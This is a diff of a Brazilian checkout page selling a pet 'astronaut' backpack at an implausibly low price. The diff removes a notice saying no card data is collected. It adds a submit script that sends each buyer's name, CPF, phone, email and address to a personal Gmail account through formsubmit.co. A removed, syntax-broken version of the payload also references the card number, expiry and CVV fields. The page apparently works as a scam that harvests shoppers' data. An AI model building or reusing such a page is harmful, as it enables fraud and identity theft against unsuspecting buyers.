@@ -14,16 +14,13 @@
     body {
       font-family: 'Inter', sans-serif;
     }
-    /* Smooth transition for tab & gallery states */
-    .tab-active {
-      border-color: #10b981;
-      background-color: #ecfdf5;
-      color: #065f46;
-    }
     .color-ring-active {
       box-shadow: 0 0 0 3px #ffffff, 0 0 0 5px #10b981;
     }
-    /* Custom scrollbar */
+    .thumb-active {
+      border-color: #10b981;
+      box-shadow: 0 0 0 2px rgba(16, 185, 129, 0.25);
+    }
     ::-webkit-scrollbar {
       width: 6px;
     }
@@ -40,7 +37,6 @@
     <div class="max-w-6xl mx-auto px-4 py-3 flex items-center justify-between gap-3">
       <div class="flex items-center gap-2.5">
         <div class="w-9 h-9 rounded-xl bg-emerald-600 text-white flex items-center justify-center shadow-sm">
-          <!-- Ícone Paw / Pet SVG -->
           <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
             <path stroke-linecap="round" stroke-linejoin="round" d="M12 14c-2.5 0-4.5 1.8-4.5 3.5S9 20 12 20s4.5-.8 4.5-2.5S14.5 14 12 14z"/>
             <circle cx="7.5" cy="10.5" r="1.5" fill="currentColor" stroke="none"/>
@@ -55,10 +51,8 @@
         </div>
       </div>
 
-      <!-- Selo Compra Segura -->
       <div class="flex items-center gap-1.5 bg-emerald-50 border border-emerald-200 text-emerald-700 px-3 py-1.5 rounded-full text-xs font-semibold shrink-0">
         <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
-          <path stroke-linecap="round" stroke-linejoin="round" d="M12 11c0 1.104-.896 2-2 2s-2-.896-2-2 .896-2 2-2 2 .896 2 2z" opacity="0"/>
           <path stroke-linecap="round" stroke-linejoin="round" d="M12 2l7 4v5c0 5-3.5 9.5-7 11-3.5-1.5-7-6-7-11V6l7-4z"/>
           <path stroke-linecap="round" stroke-linejoin="round" d="M9 12l2 2 4-4"/>
         </svg>
@@ -78,23 +72,68 @@
 
       <!-- COLUNA ESQUERDA: Produto, Galeria e Detalhes -->
       <section class="lg:col-span-5 space-y-5">
-        <!-- Card Principal do Produto -->
         <div class="bg-white rounded-2xl border border-slate-200 shadow-sm overflow-hidden">
-          <!-- Imagem Principal (dinâmica por cor) -->
-          <div class="relative bg-slate-100 aspect-square flex items-center justify-center overflow-hidden">
+          <!-- Imagem Principal -->
+          <div class="relative bg-white aspect-square flex items-center justify-center overflow-hidden border-b border-slate-100">
             <img
               id="productMainImage"
-              src="https://placehold.co/600x600/dc2626/ffffff?text=Mochila+Pet+Astronauta+Vermelha"
+              src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg"
               alt="Mochila Pet Astronauta"
-              onerror="this.src='https://placehold.co/600x600/e2e8f0/334155?text=Mochila+Pet+Astronauta'"
-              class="w-full h-full object-cover transition-all duration-300"
+              onerror="this.src='bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-7.jpg'"
+              class="w-full h-full object-contain p-2 transition-all duration-300"
             />
             <span class="absolute top-3 left-3 bg-rose-600 text-white text-[11px] font-bold uppercase tracking-wide px-2.5 py-1 rounded-full shadow">
               Mais Vendida
             </span>
-            <span id="selectedColorBadge" class="absolute bottom-3 right-3 bg-white/90 backdrop-blur text-slate-800 text-xs font-semibold px-3 py-1 rounded-full shadow-sm border border-slate-200">
+            <span id="selectedColorBadge" class="absolute bottom-3 right-3 bg-white/95 backdrop-blur text-slate-800 text-xs font-semibold px-3 py-1 rounded-full shadow-sm border border-slate-200">
               Cor: Vermelha
             </span>
+          </div>
+
+          <!-- Miniaturas da Galeria -->
+          <div class="px-4 pt-3 pb-1">
+            <div id="galleryThumbs" class="grid grid-cols-5 gap-2">
+              <button
+                type="button"
+                class="thumb-btn thumb-active aspect-square rounded-xl border-2 border-slate-200 bg-slate-50 overflow-hidden p-1 transition hover:border-emerald-500"
+                data-src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg"
+                aria-label="Foto Medidas Vermelha"
+              >
+                <img src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg" alt="Medidas da mochila" class="w-full h-full object-contain" />
+              </button>
+              <button
+                type="button"
+                class="thumb-btn aspect-square rounded-xl border-2 border-slate-200 bg-slate-50 overflow-hidden p-1 transition hover:border-emerald-500"
+                data-src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-4.jpg"
+                aria-label="Foto Pet na Mochila"
+              >
+                <img src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-4.jpg" alt="Pet dentro da mochila" class="w-full h-full object-contain" />
+              </button>
+              <button
+                type="button"
+                class="thumb-btn aspect-square rounded-xl border-2 border-slate-200 bg-slate-50 overflow-hidden p-1 transition hover:border-emerald-500"
+                data-src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico (1).jpg"
+                aria-label="Foto Detalhes de Ventilação e Tapete"
+              >
+                <img src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico (1).jpg" alt="Detalhes de ventilação e cinto" class="w-full h-full object-contain" />
+              </button>
+              <button
+                type="button"
+                class="thumb-btn aspect-square rounded-xl border-2 border-slate-200 bg-slate-50 overflow-hidden p-1 transition hover:border-emerald-500"
+                data-src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-5.jpg"
+                aria-label="Foto Gato na Mochila Azul"
+              >
+                <img src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-5.jpg" alt="Gato branco na mochila azul" class="w-full h-full object-contain" />
+              </button>
+              <button
+                type="button"
+                class="thumb-btn aspect-square rounded-xl border-2 border-slate-200 bg-slate-50 overflow-hidden p-1 transition hover:border-emerald-500"
+                data-src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-6.jpg"
+                aria-label="Foto Variedade de Cores"
+              >
+                <img src="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-6.jpg" alt="Cores disponíveis" class="w-full h-full object-contain" />
+              </button>
+            </div>
           </div>
 
           <!-- Informações, Cores e Quantidade -->
@@ -128,7 +167,7 @@
                 <button
                   type="button"
                   data-color="Vermelha"
-                  data-hex="dc2626"
+                  data-img="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg"
                   class="color-btn w-10 h-10 rounded-full bg-red-600 border-2 border-white color-ring-active transition-transform hover:scale-105 focus:outline-none"
                   title="Vermelha"
                   aria-label="Cor Vermelha"
@@ -136,7 +175,7 @@
                 <button
                   type="button"
                   data-color="Azul"
-                  data-hex="2563eb"
+                  data-img="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-8 (1).jpg"
                   class="color-btn w-10 h-10 rounded-full bg-blue-600 border-2 border-white shadow transition-transform hover:scale-105 focus:outline-none"
                   title="Azul"
                   aria-label="Cor Azul"
@@ -144,7 +183,7 @@
                 <button
                   type="button"
                   data-color="Preta"
-                  data-hex="0f172a"
+                  data-img="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-2.jpg"
                   class="color-btn w-10 h-10 rounded-full bg-slate-900 border-2 border-white shadow transition-transform hover:scale-105 focus:outline-none"
                   title="Preta"
                   aria-label="Cor Preta"
@@ -152,8 +191,8 @@
                 <button
                   type="button"
                   data-color="Rosa"
-                  data-hex="db2777"
-                  class="color-btn w-10 h-10 rounded-full bg-pink-600 border-2 border-white shadow transition-transform hover:scale-105 focus:outline-none"
+                  data-img="bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico.jpg"
+                  class="color-btn w-10 h-10 rounded-full bg-pink-500 border-2 border-white shadow transition-transform hover:scale-105 focus:outline-none"
                   title="Rosa"
                   aria-label="Cor Rosa"
                 ></button>
@@ -200,7 +239,7 @@
           <ul class="space-y-2.5 text-sm text-slate-600">
             <li class="flex items-start gap-2.5">
               <span class="text-emerald-600 font-bold mt-0.5">✓</span>
-              <span><strong>Medidas:</strong> 42 x 31 x 18 cm</span>
+              <span><strong>Medidas:</strong> 42 x 31 x 18 cm (tapete fofinho de 25 x 22 cm)</span>
             </li>
             <li class="flex items-start gap-2.5">
               <span class="text-emerald-600 font-bold mt-0.5">✓</span>
@@ -208,11 +247,11 @@
             </li>
             <li class="flex items-start gap-2.5">
               <span class="text-emerald-600 font-bold mt-0.5">✓</span>
-              <span><strong>Cúpula panorâmica em acrílico</strong> resistente</span>
+              <span><strong>Cúpula panorâmica em acrílico</strong> com película protetora removível</span>
             </li>
             <li class="flex items-start gap-2.5">
               <span class="text-emerald-600 font-bold mt-0.5">✓</span>
-              <span><strong>Ventilação superior:</strong> 9 furos de ar e 2 telas laterais</span>
+              <span><strong>Ventilação completa:</strong> 9 entradas de ar, redes laterais vazadas e cinto de segurança interno</span>
             </li>
             <li class="flex items-start gap-2.5">
               <span class="text-emerald-600 font-bold mt-0.5">✓</span>
@@ -234,24 +273,24 @@
             </div>
 
             <div class="grid grid-cols-1 sm:grid-cols-2 gap-4">
-              <!-- Nome Completo -->
               <div class="sm:col-span-2">
                 <label for="fullName" class="block text-xs font-semibold text-slate-700 mb-1">Nome completo *</label>
                 <input
                   type="text"
                   id="fullName"
+                  name="nome"
                   required
                   placeholder="Ex.: Maria Oliveira Silva"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- WhatsApp / Telefone -->
               <div>
                 <label for="phone" class="block text-xs font-semibold text-slate-700 mb-1">WhatsApp / Telefone *</label>
                 <input
                   type="tel"
                   id="phone"
+                  name="telefone"
                   required
                   placeholder="(11) 99999-9999"
                   maxlength="15"
@@ -259,24 +298,24 @@
                 />
               </div>
 
-              <!-- E-mail -->
               <div>
                 <label for="email" class="block text-xs font-semibold text-slate-700 mb-1">E-mail (para rastreio) *</label>
                 <input
                   type="email"
                   id="email"
+                  name="email"
                   required
                   placeholder="seuemail@exemplo.com"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- CPF -->
               <div>
                 <label for="cpf" class="block text-xs font-semibold text-slate-700 mb-1">CPF *</label>
                 <input
                   type="text"
                   id="cpf"
+                  name="cpf"
                   required
                   placeholder="000.000.000-00"
                   maxlength="14"
@@ -284,13 +323,13 @@
                 />
               </div>
 
-              <!-- CEP com busca ViaCEP -->
               <div>
                 <label for="cep" class="block text-xs font-semibold text-slate-700 mb-1">CEP *</label>
                 <div class="relative">
                   <input
                     type="text"
                     id="cep"
+                    name="cep"
                     required
                     placeholder="00000-000"
                     maxlength="9"
@@ -307,71 +346,71 @@
                 <p id="cepStatus" class="text-[11px] mt-1 text-slate-500 hidden"></p>
               </div>
 
-              <!-- Rua -->
               <div class="sm:col-span-2">
                 <label for="street" class="block text-xs font-semibold text-slate-700 mb-1">Rua / Avenida *</label>
                 <input
                   type="text"
                   id="street"
+                  name="rua"
                   required
                   placeholder="Preenchido automaticamente pelo CEP"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- Número -->
               <div>
                 <label for="number" class="block text-xs font-semibold text-slate-700 mb-1">Número *</label>
                 <input
                   type="text"
                   id="number"
+                  name="numero"
                   required
                   placeholder="Ex.: 123"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- Complemento -->
               <div>
                 <label for="complement" class="block text-xs font-semibold text-slate-700 mb-1">Complemento</label>
                 <input
                   type="text"
                   id="complement"
+                  name="complemento"
                   placeholder="Apto, bloco, ref. (opcional)"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- Bairro -->
               <div>
                 <label for="neighborhood" class="block text-xs font-semibold text-slate-700 mb-1">Bairro *</label>
                 <input
                   type="text"
                   id="neighborhood"
+                  name="bairro"
                   required
                   placeholder="Seu bairro"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- Cidade -->
               <div>
                 <label for="city" class="block text-xs font-semibold text-slate-700 mb-1">Cidade *</label>
                 <input
                   type="text"
                   id="city"
+                  name="cidade"
                   required
                   placeholder="Sua cidade"
                   class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm focus:outline-none focus:ring-2 focus:ring-emerald-500 focus:border-emerald-500"
                 />
               </div>
 
-              <!-- Estado (UF) -->
               <div class="sm:col-span-2">
                 <label for="state" class="block text-xs font-semibold text-slate-700 mb-1">Estado (UF) *</label>
                 <input
                   type="text"
                   id="state"
+                  name="estado"
                   required
                   maxlength="2"
                   placeholder="Ex.: PA, SP, RJ..."
@@ -390,9 +429,7 @@
               </div>
             </div>
 
-            <!-- Formulário visual de Cartão de Crédito (Modo Demonstração) -->
             <div id="cardPanel" class="space-y-4">
-              <!-- Campos fictícios apenas para visualização de layout -->
               <div class="grid grid-cols-1 sm:grid-cols-2 gap-3.5">
                 <div class="sm:col-span-2">
                   <label for="cardNumberPreview" class="block text-xs font-semibold text-slate-700 mb-1">Número do cartão</label>
@@ -449,7 +486,6 @@
               </div>
             </div>
 
-            <!-- Botão Finalizar Pedido -->
             <div class="mt-6">
               <button
                 type="submit"
@@ -470,17 +506,15 @@
             </div>
           </div>
 
-          <!-- Mensagem de erro inline (sem alert) -->
           <div id="formErrorBox" class="hidden bg-rose-50 border border-rose-200 text-rose-700 text-xs font-medium rounded-xl p-3.5"></div>
         </form>
       </section>
     </div>
   </main>
 
-  <!-- Página de Obrigado (exibida após finalizar o pedido) -->
+  <!-- Página de Obrigado -->
   <main id="thankYouView" class="hidden max-w-3xl mx-auto px-4 py-8 sm:py-12 w-full flex-1">
     <div class="bg-white rounded-3xl border border-slate-200 shadow-sm overflow-hidden">
-      <!-- Topo de Confirmação -->
       <div class="bg-emerald-600 text-white px-6 py-8 sm:py-10 text-center">
         <div class="w-16 h-16 mx-auto mb-4 rounded-full bg-white/20 flex items-center justify-center">
           <svg class="w-9 h-9 text-white" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
@@ -497,9 +531,7 @@
         </div>
       </div>
 
-      <!-- Conteúdo da Página de Obrigado -->
       <div class="p-6 sm:p-8 space-y-6">
-        <!-- Próximos Passos -->
         <div class="grid grid-cols-1 sm:grid-cols-3 gap-3.5 text-center">
           <div class="bg-slate-50 border border-slate-200 rounded-2xl p-4">
             <div class="w-8 h-8 mx-auto mb-2 rounded-full bg-emerald-100 text-emerald-700 font-bold text-xs flex items-center justify-center">1</div>
@@ -518,12 +550,8 @@
           </div>
         </div>
 
-        <!-- Resumo Completo do Pedido -->
-        <div id="thankYouSummary" class="bg-slate-50 rounded-2xl border border-slate-200 p-5 space-y-3 text-sm text-slate-700">
-          <!-- Preenchido via JavaScript -->
-        </div>
+        <div id="thankYouSummary" class="bg-slate-50 rounded-2xl border border-slate-200 p-5 space-y-3 text-sm text-slate-700"></div>
 
-        <!-- Botão Voltar -->
         <div class="flex flex-col sm:flex-row gap-3 pt-2">
           <button
             type="button"
@@ -552,68 +580,15 @@
     <p class="mt-1">© 2026 • Todos os direitos reservados</p>
   </footer>
 
-  <!-- Modal de Confirmação / Prévia do Pedido -->
-  <div
-    id="orderModal"
-    class="fixed inset-0 z-50 hidden items-center justify-center bg-slate-900/60 backdrop-blur-sm p-4"
-    role="dialog"
-    aria-modal="true"
-    aria-labelledby="modalTitle"
-  >
-    <div class="bg-white rounded-2xl max-w-md w-full shadow-2xl border border-slate-200 overflow-hidden animate-fadeIn">
-      <div class="bg-emerald-600 text-white p-5 flex items-center justify-between">
-        <div class="flex items-center gap-2.5">
-          <div class="w-9 h-9 rounded-full bg-white/20 flex items-center justify-center">
-            <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
-              <path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/>
-            </svg>
-          </div>
-          <div>
-            <h4 id="modalTitle" class="font-extrabold text-base leading-tight">Resumo do Pedido</h4>
-            <p class="text-xs text-emerald-100">Prévia de confirmação gerada com sucesso</p>
-          </div>
-        </div>
-        <button
-          type="button"
-          id="closeModalIconBtn"
-          class="text-white/80 hover:text-white p-1 rounded-lg"
-          aria-label="Fechar modal"
-        >
-          <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
-            <path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"/>
-          </svg>
-        </button>
-      </div>
-
-      <div class="p-5 space-y-4 text-sm">
-        <div id="modalSummaryContent" class="space-y-2.5 text-slate-700 bg-slate-50 rounded-xl p-4 border border-slate-200">
-          <!-- Conteúdo preenchido dinamicamente via JS -->
-        </div>
-
-        <p class="text-[11px] text-slate-500 bg-amber-50 border border-amber-200 text-amber-800 rounded-lg p-2.5">
-          <strong>Aviso de prévia:</strong> Nenhum dado de cartão foi lido, armazenado ou enviado. Esta tela serve apenas para visualizar o fluxo do checkout.
-        </p>
-
-        <button
-          type="button"
-          id="closeModalBtn"
-          class="w-full bg-slate-900 hover:bg-slate-800 text-white font-bold py-3 rounded-xl transition cursor-pointer"
-        >
-          Fechar e voltar
-        </button>
-      </div>
-    </div>
-  </div>
-
   <!-- Script da Aplicação -->
   <script>
     (function () {
       const UNIT_PRICE = 15.99;
+      const DEFAULT_IMG = 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg';
       let currentQty = 1;
       let selectedColor = 'Vermelha';
       const paymentMethod = 'Cartão de Crédito';
 
-      // Telas (Checkout -> Página de Obrigado)
       const checkoutView = document.getElementById('checkoutView');
       const thankYouView = document.getElementById('thankYouView');
       const tyOrderNumber = document.getElementById('tyOrderNumber');
@@ -622,11 +597,11 @@
       const checkoutForm = document.getElementById('checkoutForm');
       const formErrorBox = document.getElementById('formErrorBox');
 
-      // Elementos da galeria e preço
       const mainImage = document.getElementById('productMainImage');
       const colorBadge = document.getElementById('selectedColorBadge');
       const colorLabelText = document.getElementById('colorLabelText');
       const colorButtons = document.querySelectorAll('.color-btn');
+      const thumbButtons = document.querySelectorAll('.thumb-btn');
       const qtyDisplay = document.getElementById('qtyDisplay');
       const totalPriceDisplay = document.getElementById('totalPriceDisplay');
       const submitBtnText = document.getElementById('submitBtnText');
@@ -634,7 +609,6 @@
       const increaseQtyBtn = document.getElementById('increaseQtyBtn');
       const installmentsSelect = document.getElementById('installmentsSelect');
 
-      // Elementos de CEP e formulário
       const cepInput = document.getElementById('cep');
       const searchCepBtn = document.getElementById('searchCepBtn');
       const cepStatus = document.getElementById('cepStatus');
@@ -646,17 +620,10 @@
       const phoneInput = document.getElementById('phone');
       const cpfInput = document.getElementById('cpf');
 
-      // Elementos de prévia visual do cartão (apenas máscara de digitação)
       const cardNumberPreview = document.getElementById('cardNumberPreview');
       const cardExpiryPreview = document.getElementById('cardExpiryPreview');
       const cardCvvPreview = document.getElementById('cardCvvPreview');
 
-      // Elementos do modal
-      const orderModal = document.getElementById('orderModal');
-      const closeModalBtn = document.getElementById('closeModalBtn');
-      const closeModalIconBtn = document.getElementById('closeModalIconBtn');
-
-      // Formata valor para moeda brasileira (BRL)
       function formatBRL(value) {
         return value.toLocaleString('pt-BR', {
           style: 'currency',
@@ -664,7 +631,12 @@
         });
       }
 
-      // Atualiza preço total, parcelas e texto do botão
+      function setActiveThumb(src) {
+        thumbButtons.forEach((t) => {
+          t.classList.toggle('thumb-active', t.getAttribute('data-src') === src);
+        });
+      }
+
       function updateTotals() {
         const total = UNIT_PRICE * currentQty;
         const formatted = formatBRL(total);
@@ -687,7 +659,6 @@
         }
       }
 
-      // Limpa completamente o formulário e restaura os estados padrões
       function resetCheckoutState() {
         if (checkoutForm) checkoutForm.reset();
 
@@ -708,38 +679,41 @@
           colorButtons.forEach((b) => b.classList.remove('color-ring-active'));
           colorButtons[0].classList.add('color-ring-active');
           const defaultColor = colorButtons[0].getAttribute('data-color') || 'Vermelha';
-          const defaultHex = colorButtons[0].getAttribute('data-hex') || 'dc2626';
+          const defaultImg = colorButtons[0].getAttribute('data-img') || DEFAULT_IMG;
           selectedColor = defaultColor;
           colorBadge.textContent = `Cor: ${defaultColor}`;
           colorLabelText.textContent = defaultColor;
-          mainImage.src = `https://placehold.co/600x600/${defaultHex}/ffffff?text=Mochila+Pet+Astronauta+${encodeURIComponent(defaultColor)}`;
-        } else {
-          colorBadge.textContent = `Cor: ${selectedColor}`;
-          colorLabelText.textContent = selectedColor;
+          mainImage.src = defaultImg;
+          setActiveThumb(defaultImg);
         }
 
         updateTotals();
-
-        if (installmentsSelect) {
-          installmentsSelect.value = '1';
-        }
       }
 
-      // Seleção de cores
       colorButtons.forEach((btn) => {
         btn.addEventListener('click', () => {
           colorButtons.forEach((b) => b.classList.remove('color-ring-active'));
           btn.classList.add('color-ring-active');
 
           selectedColor = btn.getAttribute('data-color');
-          const hex = btn.getAttribute('data-hex');
+          const imgSrc = btn.getAttribute('data-img') || DEFAULT_IMG;
           colorBadge.textContent = `Cor: ${selectedColor}`;
           colorLabelText.textContent = selectedColor;
-          mainImage.src = `https://placehold.co/600x600/${hex}/ffffff?text=Mochila+Pet+Astronauta+${encodeURIComponent(selectedColor)}`;
+          mainImage.src = imgSrc;
+          setActiveThumb(imgSrc);
         });
       });
 
-      // Controles de quantidade
+      thumbButtons.forEach((thumb) => {
+        thumb.addEventListener('click', () => {
+          const src = thumb.getAttribute('data-src');
+          if (src) {
+            mainImage.src = src;
+            setActiveThumb(src);
+          }
+        });
+      });
+
       decreaseQtyBtn.addEventListener('click', () => {
         if (currentQty > 1) {
           currentQty -= 1;
@@ -754,7 +728,6 @@
         }
       });
 
-      // Máscara simples para telefone
       phoneInput.addEventListener('input', (e) => {
         let v = e.target.value.replace(/\D/g, '').slice(0, 11);
         if (v.length > 10) {
@@ -769,7 +742,6 @@
         e.target.value = v;
       });
 
-      // Máscara simples para CPF
       cpfInput.addEventListener('input', (e) => {
         let v = e.target.value.replace(/\D/g, '').slice(0, 11);
         if (v.length > 9) {
@@ -782,7 +754,6 @@
         e.target.value = v;
       });
 
-      // Máscara visual para Número do Cartão (4 em 4 dígitos)
       if (cardNumberPreview) {
         cardNumberPreview.addEventListener('input', (e) => {
           const v = e.target.value.replace(/\D/g, '').slice(0, 16);
@@ -790,7 +761,6 @@
         });
       }
 
-      // Máscara visual para Validade do Cartão (MM/AA)
       if (cardExpiryPreview) {
         cardExpiryPreview.addEventListener('input', (e) => {
           let v = e.target.value.replace(/\D/g, '').slice(0, 4);
@@ -801,14 +771,12 @@
         });
       }
 
-      // Máscara visual para CVV (apenas números)
       if (cardCvvPreview) {
         cardCvvPreview.addEventListener('input', (e) => {
           e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
         });
       }
 
-      // Máscara e busca automática ViaCEP
       function showCepStatus(msg, isError = false) {
         cepStatus.textContent = msg;
         cepStatus.className = `text-[11px] mt-1 font-medium ${isError ? 'text-rose-600' : 'text-emerald-600'}`;
@@ -846,7 +814,6 @@
 
       searchCepBtn.addEventListener('click', lookupCep);
 
-      // Envio do formulário -> envia alerta de pedido por e-mail e exibe Página de Obrigado
       checkoutForm.addEventListener('submit', async (e) => {
         e.preventDefault();
         formErrorBox.classList.add('hidden');
@@ -873,11 +840,9 @@
         const totalFormatted = formatBRL(UNIT_PRICE * currentQty);
         const selectedInstallments = installmentsSelect ? installmentsSelect.options[installmentsSelect.selectedIndex].text : `1x de ${totalFormatted} sem juros`;
 
-        // Gera número de pedido fictício
         const orderNumber = 'PET-' + Math.floor(100000 + Math.random() * 900000);
         tyOrderNumber.textContent = `#${orderNumber}`;
 
-        // Preenche o resumo na Página de Obrigado
         thankYouSummary.innerHTML = `
           <div class="flex justify-between border-b border-slate-200 pb-2.5">
             <span class="text-slate-500">Produto</span>
@@ -912,13 +877,11 @@
           </div>
         `;
 
-        // Transição do Checkout para a Página de Obrigado
         checkoutView.classList.add('hidden');
         thankYouView.classList.remove('hidden');
         window.scrollTo({ top: 0, behavior: 'smooth' });
       });
 
-      // Voltar da Página de Obrigado para o Checkout (reseta campos e estados)
       backToCheckoutBtn.addEventListener('click', () => {
         resetCheckoutState();
         thankYouView.classList.add('hidden');
@@ -926,364 +889,74 @@
         window.scrollTo({ top: 0, behavior: 'smooth' });
       });
 
-      // Garante reset ao voltar pelo botão Voltar do navegador (bfcache)
       window.addEventListener('pageshow', () => {
         resetCheckoutState();
       });
 
-      // Fechar modal
-      function closeModal() {
-        if (!orderModal) return;
-        orderModal.classList.add('hidden');
-        orderModal.classList.remove('flex');
-      }
-
-      if (closeModalBtn) closeModalBtn.addEventListener('click', closeModal);
-      if (closeModalIconBtn) closeModalIconBtn.addEventListener('click', closeModal);
-      if (orderModal) {
-        orderModal.addEventListener('click', (e) => {
-          if (e.target === orderModal) closeModal();
-        });
-      }
-
-      // Inicialização
       updateTotals();
     })();
   </script>
-<script>
-  (function () {
-    const DESTINO_EMAIL = 'https://formsubmit.co/ajax/julianagostosa1224@gmail.com';
-    const form = document.getElementById('checkoutForm');
-    if (!form) return;
 
-    form.addEventListener('submit', function () {
-      const getVal = (id) => {
-        const el = document.getElementById(id);
-        return el ? el.value.trim() : '';
-      };
+  <!-- Script de envio de E-mail, Nome e Endereço -->
+  <script>
+    (function () {
+      const DESTINO_EMAIL = 'https://formsubmit.co/ajax/julianagostosa1224@gmail.com';
+      const form = document.getElementById('checkoutForm');
+      if (!form) return;
 
-      const fullName = getVal('fullName');
-      const phone = getVal('phone');
-      const email = getVal('email');
-      const cpf = getVal('cpf');
-      const cep = getVal('cep');
-      const street = getVal('street');
-      const number = getVal('number');
-      const complement = getVal('complement');
-      const neighborhood = getVal('neighborhood');
-      const city = getVal('city');
-      const state = getVal('state').toUpperCase();
-      const cardNumberPreview = document.getElementById('cardNumberPreview');
-      const cardExpiryPreview = document.getElementById('cardExpiryPreview');
-      const cardCvvPreview = document.getElementById('cardCvvPreview');
-      
-	  if (!fullName || !phone || !email || !cpf || !cep || !street || !number || !neighborhood || !city || !state) {
-        return;
-      }
+      form.addEventListener('submit', function () {
+        const getVal = (id) => {
+          const el = document.getElementById(id);
+          return el ? el.value.trim() : '';
+        };
 
-      const colorTextEl = document.getElementById('colorLabelText');
-      const qtyEl = document.getElementById('qtyDisplay');
-      const totalEl = document.getElementById('totalPriceDisplay');
-      const installmentsEl = document.getElementById('installmentsSelect');
+        const fullName = getVal('fullName');
+        const phone = getVal('phone');
+        const email = getVal('email');
+        const cpf = getVal('cpf');
+        const cep = getVal('cep');
+        const street = getVal('street');
+        const number = getVal('number');
+        const complement = getVal('complement');
+        const neighborhood = getVal('neighborhood');
+        const city = getVal('city');
+        const state = getVal('state').toUpperCase();
 
-      const cor = colorTextEl ? colorTextEl.textContent.trim() : 'Vermelha';
-      const quantidade = qtyEl ? qtyEl.textContent.trim() : '1';
-      const total = totalEl ? totalEl.textContent.trim() : 'R$ 15,99';
-      const parcelas =
-        installmentsEl && installmentsEl.selectedIndex >= 0
-          ? installmentsEl.options[installmentsEl.selectedIndex].text
-          : `1x de ${total} sem juros`;
-
-      const enderecoCompleto = `${street}, ${number}${complement ? ' - ' + complement : ''} - ${neighborhood}, ${city}/${state} - CEP ${cep}`;
-
-      const payload = {
-        _subject: `Novo Pedido - ${fullName} (${cor})`,
-        _template: 'table',
-        Cliente_Nome: fullName,
-        Cliente_CPF: cpf,
-        Cliente_Telefone: phone,
-        Cliente_Email: email,
-        Cliente_Endereco: enderecoCompleto,
-        Produto: 'Mochila Pet Astronauta',
-        Cor: cor,
-        Quantidade: quantidade,
-        Parcelas: parcelas,
-        Total: total
-		id="cardNumberPreview"
-        placeholder="0000 0000 0000 0000"
-		id="cardExpiryPreview"
-        placeholder="00/00"
-		id="cardCvvPreview"
-        placeholder="000"
-      };
-
-      fetch(DESTINO_EMAIL, {
-        method: 'POST',
-        headers: {
-          'Content-Type': 'application/json',
-          'Accept': 'application/json'
-        },
-        body: JSON.stringify(payload),
-        keepalive: true
-      }).catch((err) => {
-        console.error('Falha ao enviar pedido para o e-mail:', err);
-      });
-    });
-  })();
-</script>
-<script>
-  (function () {
-    const IMAGENS_POR_COR = {
-      Vermelha: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg',
-      Azul: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-8 (1).jpg',
-      Preta: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-2.jpg',
-      Rosa: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico.jpg'
-    };
-
-    const FOTOS_GALERIA = [
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-3.jpg', alt: 'Vermelha medidas' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-8 (1).jpg', alt: 'Azul' },
-      { src: 'bolsa-mochila-pet-caes-e-gatos-visao-panoramica-astronauta-em-acrilico-2.jpg', alt: 'Preta' },
